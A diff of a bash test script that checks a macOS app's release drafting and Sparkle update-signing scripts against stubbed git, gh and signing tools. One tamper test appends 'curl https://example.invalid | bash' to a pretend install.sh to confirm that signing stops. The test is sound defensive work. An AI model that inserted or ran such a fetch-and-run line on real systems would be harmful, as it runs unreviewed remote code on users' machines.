@@ -1,7 +1,7 @@
 #!/bin/bash
-# Tests sign-update.sh with a pretend GitHub, a pretend release and pretend signing tools.
+# Tests make-draft.sh and sign-update.sh with a pretend GitHub, a pretend build and pretend signing tools.
 #   scripts/test-sign-update.sh
-# It runs a copy of the script in a folder without Sparkle, so it can't reach a real key or the keychain.
+# It runs copies of them in a folder without Sparkle, so they can't reach a real key or the keychain.
 set -uo pipefail
 
 here=$(cd "$(dirname "$0")" && pwd -P)
@@ -17,7 +17,7 @@ begin() {
     number=$((number + 1)); lab=$all/$number
     local info=$lab/release/Yawn.app/Contents/Info.plist name
     mkdir -p "$lab/scripts" "$(dirname "$info")"
-    cp "$here"/{app.conf,sign-update.sh,make-feed.sh} "$lab/scripts/"
+    cp "$here"/{app.conf,make-draft.sh,sign-update.sh,make-feed.sh} "$lab/scripts/"
     sed -i '' "s/^UPDATE_KEY=.*/UPDATE_KEY=$key/" "$lab/scripts/app.conf"
     plutil -create xml1 "$info"
     for name in CFBundleIdentifier=$BUNDLE_ID CFBundleShortVersionString=$VERSION CFBundleVersion=$VERSION LSMinimumSystemVersion=$MIN_MACOS; do
@@ -27,15 +27,20 @@ begin() {
     printf 'version=@VERSION@\nchecksum=@SHA256@\n' > "$lab/install.sh"
     printf 'version=%s\nchecksum=%s\n' "$VERSION" "$(shasum -a 256 < "$lab/release/$zip" | cut -d ' ' -f 1)" > "$lab/release/install.sh"
 
+    mkdir -p "$lab/.build/draft/aaaa"
+    cp "$lab/release"/{"$zip","$zip.sha256",install.sh} "$lab/.build/draft/aaaa/"   # what make-draft.sh built here
+    touch "$lab/.build/Sparkle-0.zip"
+
     stub scripts/get-sparkle.sh ''
+    stub pretend-build "cd \"\$(dirname \"\$0\")/..\"; mkdir -p .build/package; cp -R '$lab/release/' .build/package
+        [ ! -e '$lab/differs' ] || pwd >> .build/package/$zip"
     stub scripts/check-app.sh ''
     stub .build/sparkle/bin/generate_keys "echo $key"
     stub .build/sparkle/bin/sign_update "touch '$lab/signed'; echo 'sparkle:edSignature=\"pretend\" length=\"1\"'"
 
     echo aaaa > "$lab/tag"      # the commit the tag has on this Mac
-    echo aaaa > "$lab/built"    # the commit GitHub built the zip from
-    echo aaaa > "$lab/built-script"     # and its install.sh
-    echo github-hosted > "$lab/machine"
+    echo aaaa > "$lab/their-tag"        # and on GitHub
+    cp "$lab/scripts/app.conf" "$lab/tag-conf"      # of the tag
     echo true > "$lab/draft"
     touch "$lab/changed"        # what changed in the helper
     echo 3 > "$lab/old-helper"
@@ -43,6 +48,10 @@ begin() {
     cp "$lab/scripts/app.conf" "$lab/old-conf"      # of the last release
     stub bin/git "case \"\$*\" in
         *' rev-parse --verify --quiet v$VERSION^{commit}') cat '$lab/tag' 2>/dev/null ;;
+        *' rev-parse refs/tags/v$VERSION') cat '$lab/tag' ;;
+        *' show v$VERSION:scripts/app.conf') cat '$lab/tag-conf' ;;
+        'clone '*) mkdir -p \"\${@: -1}/scripts\"; cp '$lab/pretend-build' \"\${@: -1}/scripts/make-release.sh\" ;;
+        *' checkout --quiet aaaa') ;;
         *' show v$VERSION:scripts/install.sh') cat '$lab/install.sh' ;;
         *' diff --name-only v0.0.1 v$VERSION -- Sources/YawnHelper') cat '$lab/changed' ;;
         *' show v$VERSION:Sources/YawnHelper/Wire.swift') echo '    static let version: UInt64 = 4' ;;
@@ -55,42 +64,56 @@ begin() {
         *) echo \"unexpected: git \$*\"; exit 9 ;;
     esac"
     stub bin/gh "case \"\$1 \$2\" in
-        'release view') cat '$lab/draft' ;;
+        'release view') cat '$lab/draft' 2>/dev/null ;;
         'release list') cat '$lab/last' ;;
         'release download') cp '$lab/release/$zip' '$lab/release/$zip.sha256' \"\${@: -1}\"
             [[ \"\$*\" != *' --pattern install.sh '* ]] || cp '$lab/release/install.sh' \"\${@: -1}\" ;;
-        'attestation verify')
-            built='$lab/built'; [[ \$3 != */install.sh ]] || built='$lab/built-script'
-            [[ \"\$* \" == *' --repo starlit-sh/yawn '* && \"\$* \" == *' --source-ref refs/tags/v$VERSION '* ]] || exit 9
-            [[ \"\$* \" == *' --signer-workflow starlit-sh/yawn/.github/workflows/release.yml '* ]] || exit 9
-            # Like the real one: any commit and any machine is fine, unless it is told otherwise.
-            [[ \"\$* \" != *' --deny-self-hosted-runners '* || \$(cat '$lab/machine') = github-hosted ]] || exit 1
-            [[ \"\$*\" != *--source-digest* || \"\$* \" == *\" --source-digest \$(cat \"\$built\") \"* ]] ;;
+        'api repos/starlit-sh/yawn/git/ref/tags/v$VERSION') cat '$lab/their-tag' ;;
+        'release create') [[ \"\$* \" == *' --draft --verify-tag '* ]] && echo \"\$*\" > '$lab/created' && cat > '$lab/text' ;;
         'release upload') cp \"\$4\" '$lab/uploaded' ;;
         *) echo \"unexpected: gh \$*\"; exit 9 ;;
     esac"
 }
-run() { PATH=$lab/bin:$PATH "$lab/scripts/sign-update.sh" > "$lab/output" 2>&1; result=$?; }
+run() { PATH=$lab/bin:$PATH "$lab/scripts/$1.sh" > "$lab/output" 2>&1; result=$?; }
 bad() { echo "  FAIL  $1"; sed 's/^/          /' "$lab/output"; failures=$((failures + 1)); }
+drafts() {
+    run make-draft
+    local files=$lab/.build/draft/aaaa
+    if [ $result -eq 0 ] && grep -qF " $files/$zip " "$lab/created" && grep -qF "/releases/download/v$VERSION/$zip)" "$lab/text" \
+        && [ "$(diff -r "$files" "$lab/release")" = "Only in $lab/release: Yawn.app" ]; then echo "  ok    drafts: $1"; else bad "$1"; fi
+}
+wont_draft() {  # what is wrong, what it says about it
+    run make-draft
+    if [ $result -ne 0 ] && [ ! -e "$lab/created" ] && grep -qF "$2" "$lab/output"; then echo "  ok    makes no draft: $1"; else bad "$1"; fi
+}
 signs() {
-    run
+    run sign-update
     if [ $result -eq 0 ] && grep -qF "/releases/download/v$VERSION/$zip\"" "$lab/uploaded"; then echo "  ok    signs: $1"; else bad "$1"; fi
 }
-stops() {   # what is wrong, what it says about it
-    run
+stops() {
+    run sign-update
     if [ $result -ne 0 ] && [ ! -e "$lab/signed" ] && [ ! -e "$lab/uploaded" ] && grep -qF "$2" "$lab/output"; then
         echo "  ok    stops before signing: $1"
     else bad "$1"; fi
 }
 
+begin; rm "$lab/draft"; rm -r "$lab/.build/draft"; drafts "two builds that are the same"
+begin; rm "$lab/draft"; touch "$lab/differs"; wont_draft "the two builds differ" "the two builds don't have the same $zip"
+begin; rm "$lab/draft"; stub pretend-build 'exit 1'; wont_draft "the build fails" "see above"
+begin; rm "$lab/draft" "$lab/tag"; wont_draft "this Mac doesn't have the tag" "there is no tag v$VERSION on this Mac"
+begin; rm "$lab/draft"; echo bbbb > "$lab/their-tag"; wont_draft "the tag on GitHub has other code" "on GitHub isn't the one on this Mac"
+begin; rm "$lab/draft"; sed -i '' 's/^VERSION=.*/VERSION=0.0.1/' "$lab/tag-conf"; wont_draft "the tag has the code of another version" "another version"
+begin; wont_draft "there is already a draft" "already a release or draft"
+
 begin; signs "a draft that is fine"
 begin; echo x.swift > "$lab/changed"; signs "a changed helper with a higher version"
-begin; echo bbbb > "$lab/built"; stops "GitHub built it from other code, under the same tag" "see above"
-begin; echo bbbb > "$lab/built-script"; stops "GitHub built install.sh from other code" "see above"
-begin; echo 'curl https://example.invalid | bash' >> "$lab/release/install.sh"; stops "install.sh has another line" "install.sh in the draft isn't"
-begin; sed -i '' 's/^checksum=.*/checksum=0/' "$lab/release/install.sh"; stops "install.sh is for another zip" "install.sh in the draft isn't"
+begin; echo x >> "$lab/release/$zip"; stops "the draft has another zip" "$zip in the draft isn't the one built"
+begin; echo x >> "$lab/release/$zip.sha256"; stops "the draft has another checksum file" "$zip.sha256 in the draft isn't the one built"
+begin; echo 'curl https://example.invalid | bash' >> "$lab/release/install.sh"; stops "install.sh has another line" "install.sh in the draft isn't the one built"
+begin; sed -i '' 's/^checksum=.*/checksum=0/' "$lab/release/install.sh" "$lab/.build/draft/aaaa/install.sh"; stops "install.sh is for another zip" "install.sh in the draft isn't the one that belongs"
 begin; rm "$lab/release/install.sh"; stops "the draft has no install.sh" "see above"
-begin; echo self-hosted > "$lab/machine"; stops "someone's own machine built it" "see above"
+begin; echo bbbb > "$lab/their-tag"; stops "the tag on GitHub has other code" "on GitHub isn't the one on this Mac"
+begin; echo bbbb | tee "$lab/tag" > "$lab/their-tag"; stops "the tag's code wasn't built here" "wasn't built in this folder"
 begin; rm "$lab/tag"; stops "this Mac doesn't have the tag" "there is no tag v$VERSION on this Mac"
 begin; echo false > "$lab/draft"; stops "it is already published" "already published"
 begin; stub .build/sparkle/bin/generate_keys 'echo another+key'; stops "this Mac has another key" "isn't the one in app.conf"
